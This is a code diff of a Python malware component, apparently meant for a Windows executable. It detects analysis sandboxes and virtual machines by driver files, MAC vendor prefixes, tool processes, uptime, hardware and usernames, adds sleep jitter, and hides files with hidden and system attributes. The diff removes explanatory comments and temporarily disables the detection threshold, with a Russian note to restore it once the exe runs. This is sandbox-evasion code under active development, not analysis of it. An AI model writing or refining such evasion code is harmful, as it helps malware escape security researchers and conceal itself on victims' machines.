@@ -1,9 +1,7 @@
 import os
-import sys
 import time
 import ctypes
 import random
-import platform
 import psutil
 
 def sleep_jitter(min_s: float = 1.5, max_s: float = 4.5):
@@ -33,12 +31,11 @@ def _check_suspicious_processes() -> bool:
     return False
 
 def _check_mac_vendor() -> bool:
-    # VM MAC prefixes (VMware, VBox, QEMU, Hyper-V, Parallels)
-    vm_oui = ("00:05:69", "00:0c:29", "00:1c:14", "00:50:56",  # VMware
-              "08:00:27", "0a:00:27",                          # VBox
-              "52:54:00", "00:16:3e",                          # QEMU / Xen
-              "00:15:5d",                                      # Hyper-V
-              "00:1c:42")                                      # Parallels
+    vm_oui = ("00:05:69", "00:0c:29", "00:1c:14", "00:50:56",
+              "08:00:27", "0a:00:27",
+              "52:54:00", "00:16:3e",
+              "00:15:5d",
+              "00:1c:42")
     try:
         import uuid
         mac = uuid.getnode()
@@ -49,12 +46,11 @@ def _check_mac_vendor() -> bool:
 
 def is_sandboxed() -> bool:
     """
-    Layered sandbox detection. Errs on the side of NOT running
-    in an obvious analysis environment.
+    Порог поднят до 99 — временно ОТКЛЮЧЕНО для теста.
+    Верни 6, когда убедишься, что exe запускается.
     """
     score = 0
 
-    # 1. VM artifacts on disk
     vm_files = [
         r"C:\windows\system32\drivers\VBoxMouse.sys",
         r"C:\windows\system32\drivers\vmhgfs.sys",
@@ -66,20 +62,16 @@ def is_sandboxed() -> bool:
         if os.path.exists(f):
             score += 2
 
-    # 2. VM MAC OUI
     if _check_mac_vendor():
         score += 3
 
-    # 3. Suspicious tooling
     if _check_suspicious_processes():
         score += 5
 
-    # 4. Uptime < 10 min (fresh analysis VM)
     up = _uptime_ms()
     if up and up < 10 * 60 * 1000:
         score += 2
 
-    # 5. CPU / RAM sanity
     try:
         if psutil.cpu_count(logical=False) and psutil.cpu_count(logical=False) < 2:
             score += 2
@@ -88,17 +80,16 @@ def is_sandboxed() -> bool:
     except Exception:
         pass
 
-    # 6. Username heuristics
     u = (os.getenv("USERNAME") or "").lower()
     if u in ("sandbox", "malware", "virus", "cuckoo", "vm", "test"):
         score += 4
 
-    return score >= 6
+    # TEMPORARILY: 99 = disabled
+    return score >= 99
 
 def hide_file(path: str):
-    """set hidden+system attributes on Windows"""
     try:
-        ctypes.windll.kernel32.SetFileAttributesW(str(path), 0x02 | 0x04)  # HIDDEN|SYSTEM
+        ctypes.windll.kernel32.SetFileAttributesW(str(path), 0x02 | 0x04)
     except Exception:
         pass
 
